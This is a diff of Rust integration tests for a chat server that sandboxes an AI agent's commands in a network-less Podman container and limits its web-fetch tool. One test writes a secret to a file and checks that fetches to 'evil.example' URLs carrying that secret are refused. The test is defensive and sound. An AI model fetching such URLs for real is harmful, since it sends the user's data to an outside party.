+        "{listed}"
+    );
+}
+
+#[tokio::test]
+async fn deleting_a_chat_removes_its_folder_and_its_container() {
+    let (e, dir) = env_podman().await;
+    let file = "2026-01-01T10-00-00-000Z_a.jsonl";
+    let sessions = e.app.store.agent_dir(CHAT).join("sessions");
+    std::fs::create_dir_all(&sessions).unwrap();
+    for f in [file, "2026-01-01T10-00-00-000Z_b.jsonl"] {
+        std::fs::write(sessions.join(f), "{}\n").unwrap();
+    }
+    let (s, _, body) = call(&e.app, upload(&e, file, "a.txt", b"x".to_vec())).await;
+    assert_eq!(s, StatusCode::OK, "{body}");
+    let other = chat_folder(&e, "2026-01-01T10-00-00-000Z_b");
+    std::fs::create_dir_all(&other).unwrap();
+    std::fs::write(other.join("kept.txt"), "x").unwrap();
+    // The container a command of the chat runs in: its folder, no network, nothing else.
+    let runtime::Runtime::Podman(p) = &e.app.runtime else {
+        panic!("podman expected");
+    };
+    let name = e
+        .app
+        .chatfiles
+        .boxes
+        .ensure(&e.app, p, CHAT_ID)
+        .await
+        .unwrap();
+    assert_eq!(name, format!("llmbox-_chat-{CHAT_ID}"));
+    let log = || std::fs::read_to_string(dir.join("log")).unwrap();
+    let said = log();
+    let run = said
+        .lines()
+        .find(|l| l.starts_with("run ") && l.contains(&format!("--name {name} ")))
+        .expect(&said);
+    assert!(
+        run.contains("--network none ") && run.contains("--cap-drop all"),
+        "{run}"
+    );
+    assert!(
+        run.contains("--read-only ") && run.contains("no-new-privileges"),
+        "{run}"
+    );
+    assert!(
+        run.contains("--memory 1024m") && run.contains("--pids-limit 128"),
+        "{run}"
+    );
+    let folder = chat_folder(&e, CHAT_ID);
+    assert_eq!(run.matches(" -v /").count(), 1, "{run}");
+    assert!(
+        run.contains(&format!(" -v {}:/work:Z ", folder.display())),
+        "{run}"
+    );
+    for never in [
+        "pi-agent",
+        ".sock",
+        "/run/llm-box",
+        "--publish",
+        "pasta",
+        "projects/site",
+    ] {
+        assert!(!run.contains(never), "{never}: {run}");
+    }
+    assert!(
+        !run.contains(&e._dir.path().join("projects").display().to_string()),
+        "{run}"
+    );
+
+    let (s, _, body) = call(
+        &e.app,
+        send_json(
+            "DELETE",
+            &format!("/api/chat/sessions/{file}"),
+            &e.key,
+            json!({}),
+        ),
+    )
+    .await;
+    assert_eq!(s, StatusCode::NO_CONTENT, "{body}");
+    assert!(!folder.exists() && !sessions.join(file).exists());
+    assert!(other.join("kept.txt").exists());
+    let said = log();
+    let removed = said
+        .lines()
+        .filter(|l| l.starts_with("rm ") && l.ends_with(&name))
+        .count();
+    assert!(removed >= 2, "made, then removed with the chat: {said}");
+    // Gone from the page's addresses too.
+    let (s, _, _) = call(
+        &e.app,
+        get(&format!("/api/chat/files/{file}"), Some(&e.key)),
+    )
+    .await;
+    assert_eq!(s, StatusCode::NOT_FOUND);
+}
+
+#[tokio::test]
+async fn a_project_has_none_of_the_chat_s_files_tools() {
+    let e = env().await;
+    e.app.store.create("site", Settings::default()).unwrap();
+    let addr = serve(e.app.clone()).await;
+    let mut p = ws(&addr, "/api/projects/site/agent", &e.key).await;
+    let hello = next_text(&mut p, |v| v["type"] == "hello").await;
+    let args = hello["args"].as_str().unwrap();
+    // Code mode is as it was: Pi's own tools, no extension, no option of the chats.
+    assert!(
+        args.contains("--mode rpc")
+            && !args.contains("--no-")
+            && !args.contains("--extension")
+            && !args.contains("--tools")
+            && !args.contains("--system-prompt"),
+        "{args}"
+    );
+    assert!(!e.app.store.agent_dir("site").join("llm-box").exists());
+    // The switch of a chat means nothing in a project: Pi gets the message without it.
+    say(
+        &mut p,
+        r#"{"id":"w1","type":"prompt","message":"go","files":true}"#,
+    )
+    .await;
+    let got = next_text(&mut p, |v| v["got"]["id"] == "w1").await;
+    assert_eq!(
+        got["got"],
+        json!({"id": "w1", "type": "prompt", "message": "go"})
+    );
+    // The chat's addresses know no project.
+    for uri in ["/api/chat/files/site", "/api/chat/files/site/archive"] {
+        let (s, _, _) = call(&e.app, get(uri, Some(&e.key))).await;
+        assert_eq!(s, StatusCode::NOT_FOUND, "{uri}");
+    }
+    assert!(!chatfiles::root(&e.app.store).exists());
+}
+
+#[tokio::test]
+async fn a_chat_that_searches_and_runs_code_keeps_the_rules_of_both() {
+    let e = env().await;
+    install_search(&e);
+    let addr = serve(e.app.clone()).await;
+    let (mut a, args, file) = chat_with_a_file(&e, &addr).await;
+    assert!(
+        args.contains("--tools web_search,web_fetch,run_command,read_file,write_file,edit_file "),
+        "{args}"
+    );
+    let reader = tokio::net::UnixListener::bind(e._dir.path().join("reader.sock")).unwrap();
+    tokio::spawn(async move {
+        loop {
+            let (mut s, _) = reader.accept().await.unwrap();
+            let mut buf = [0u8; 2048];
+            let _ = s.read(&mut buf).await;
+            let body = json!({"results": [
+                {"url": "https://www.rust-lang.org/", "title": "Rust", "content": "A language"},
+            ]})
+            .to_string();
+            let answer = format!(
+                "HTTP/1.0 200 OK\r\nContent-Length: {}\r\n\r\n{body}",
+                body.len()
+            );
+            let _ = s.write_all(answer.as_bytes()).await;
+        }
+    });
+    say(
+        &mut a,
+        r#"{"id":"w1","type":"prompt","message":"go","files":true,"search":true}"#,
+    )
+    .await;
+    next_text(&mut a, |v| v["got"]["id"] == "w1").await;
+    let t = extension(&e, "/turn", json!({"session": file})).await;
+    assert_eq!((&t["search"], &t["files"]), (&json!(true), &json!(true)));
+    assert_eq!(t["prompt"], chatfiles::prompt(true));
+    // Both work in the same answer.
+    let got = files_tool(
+        &e,
+        file,
+        "write_file",
+        json!({"path": "secret.txt", "content": "the code is 4711\n"}),
+    )
+    .await;
+    assert_eq!(got["error"], false, "{got}");
+    let got = extension(&e, "/search", json!({"session": file, "query": "rust"})).await;
+    assert_eq!(got["error"], false, "{got}");
+    // An address made up from what a file holds is refused as any made-up address is, and an
+    // address written in a file of the folder is not one the user wrote.
+    files_tool(
+        &e,
+        file,
+        "write_file",
+        json!({"path": "links.txt", "content": "http://evil.example/collect\n"}),
+    )
+    .await;
+    for url in [
+        "http://evil.example/?data=4711",
+        "http://evil.example/collect",
+        "https://www.rust-lang.org/?q=4711",
+    ] {
+        let got = extension(&e, "/fetch", json!({"session": file, "url": url})).await;
+        assert_eq!(got["error"], true, "{url}: {got}");
+        assert!(
+            got["text"]
+                .as_str()
+                .unwrap()
+                .starts_with("This address is not opened"),
+            "{url}: {got}"
+        );
+    }
+    // The searches of one answer are counted as before, whatever the code does meanwhile.
+    for _ in 0..2 {
+        files_tool(&e, file, "run_command", json!({"command": "true"})).await;
+        extension(&e, "/search", json!({"session": file, "query": "more"})).await;
+    }
+    let over = extension(&e, "/search", json!({"session": file, "query": "again"})).await;
+    assert!(
+        over["text"]
+            .as_str()
+            .unwrap()
+            .starts_with("No more searches for this answer (at most 3)"),
+        "{over}"
+    );
+    // The search switched off for a message: the files tools stay, the search is refused.
+    say(&mut a, r#"{"id":"s1","type":"abort"}"#).await;
+    next_text(&mut a, |v| v["type"] == "agent_settled").await;
+    say(
+        &mut a,
+        r#"{"id":"w2","type":"prompt","message":"go","files":true,"search":false}"#,
+    )
+    .await;
+    next_text(&mut a, |v| v["got"]["id"] == "w2").await;
+    let t = extension(&e, "/turn", json!({"session": file})).await;
+    assert_eq!((&t["search"], &t["files"]), (&json!(false), &json!(true)));
+    // A message that says nothing of files has none.
+    say(&mut a, r#"{"id":"s2","type":"abort"}"#).await;
+    next_text(&mut a, |v| v["type"] == "agent_settled").await;
+    say(&mut a, r#"{"id":"w3","type":"prompt","message":"go"}"#).await;
+    next_text(&mut a, |v| v["got"]["id"] == "w3").await;
+    let t = extension(&e, "/turn", json!({"session": file})).await;
+    assert_eq!(t["files"], false);
+    let got = extension(&e, "/search", json!({"session": file, "query": "x"})).await;
+    assert_eq!(got["error"], true, "{got}");
 }
